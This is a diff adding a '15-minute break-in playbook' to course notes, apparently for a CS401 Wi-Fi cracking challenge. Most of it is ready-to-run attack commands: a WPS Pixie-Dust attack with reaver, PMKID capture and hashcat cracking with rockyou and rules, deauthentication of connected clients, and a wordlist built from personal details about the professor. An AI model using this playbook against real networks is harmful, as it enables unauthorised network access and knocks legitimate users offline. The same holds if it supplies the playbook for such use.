@@ -118,3 +118,61 @@ professor's habits (their name, the course code `CS401`, the year, the room).
 - Use **WPA3 (SAE)**, which resists offline dictionary attacks by design.
 - The weakness is almost never the cipher — it's the **password**. Same theme as
   the main project: strong crypto fails on weak keys/passwords.
+
+---
+
+## ⏱️ The 15-minute break-in playbook (do-this-in-order)
+
+**Reality:** you only win in 15 min if the password is weak/guessable OR the AP
+has WPS. Prepare BEFORE the clock starts, then run in parallel.
+
+### Prepare beforehand (not counted in the 15 min)
+```bash
+sudo apt install -y aircrack-ng hcxtools hcxdumptool reaver hashcat
+# get rockyou + rules ready:
+gunzip -k /usr/share/wordlists/rockyou.txt.gz 2>/dev/null   # or download rockyou.txt
+# build a SMALL targeted list of likely guesses (fast, high hit-rate):
+printf '%s\n' CS401 cs401 msa2024 MSA2024 Cairo2024 egypt2024 \
+  password123 12345678 11111111 eyadmg8910 $(date +%Y) > targeted.txt
+cat targeted.txt rockyou.txt > combined.txt
+# test your whole pipeline once on your OWN hotspot so you're fast on the day.
+```
+
+### During the 15 minutes — run both tracks at once
+
+**Track A — WPS (works in SECONDS on vulnerable ROUTERS, any password):**
+```bash
+sudo airmon-ng check kill && sudo airmon-ng start wlo1
+sudo wash -i wlo1                       # is WPS enabled on the target?
+sudo reaver -i wlo1 -b <AP_BSSID> -c <CH> -K 1 -vv   # Pixie-Dust (offline, fast)
+```
+If WPS is on and the router is vulnerable, this hands you the WPA key directly —
+your best shot at a *guaranteed* fast win. (Phone hotspots have no WPS → skip.)
+
+**Track B — PMKID + GPU crack (no client needed, fast if password is weak):**
+```bash
+sudo hcxdumptool -i wlo1 -o d.pcapng --enable_status=1   # ~1-2 min, then Ctrl+C
+hcxpcapngtool -o h.22000 d.pcapng
+hashcat -m 22000 h.22000 targeted.txt                    # try your guesses first (seconds)
+hashcat -m 22000 h.22000 rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+```
+Your GTX 1050 Ti does WPA2 at ~tens–hundreds of kH/s, so **rockyou (~14M) finishes
+in ~1-3 min** — if the password is in it (or a best64 mutation of it), you're in.
+
+### If there's a connected client (speeds up handshake capture)
+```bash
+sudo airodump-ng --bssid <AP_BSSID> -c <CH> -w cap wlo1      # watch for "WPA handshake"
+sudo aireplay-ng --deauth 3 -a <AP_BSSID> -c <CLIENT_MAC> wlo1
+hcxpcapngtool -o h.22000 cap-01.cap && hashcat -m 22000 h.22000 rockyou.txt -r best64.rule
+```
+
+### Best single bet
+- **Router with WPS →** Pixie-Dust (`reaver -K`): fastest, password-independent.
+- **Otherwise →** PMKID + `hashcat rockyou + best64`, with a **targeted.txt tried first**.
+- **Grow `targeted.txt`** with anything you know about the professor (name, course,
+  room, year). Human-chosen lab passwords are usually in reach of rockyou+rules.
+
+### Restore afterwards
+```bash
+sudo airmon-ng stop wlo1 && sudo systemctl restart NetworkManager
+```
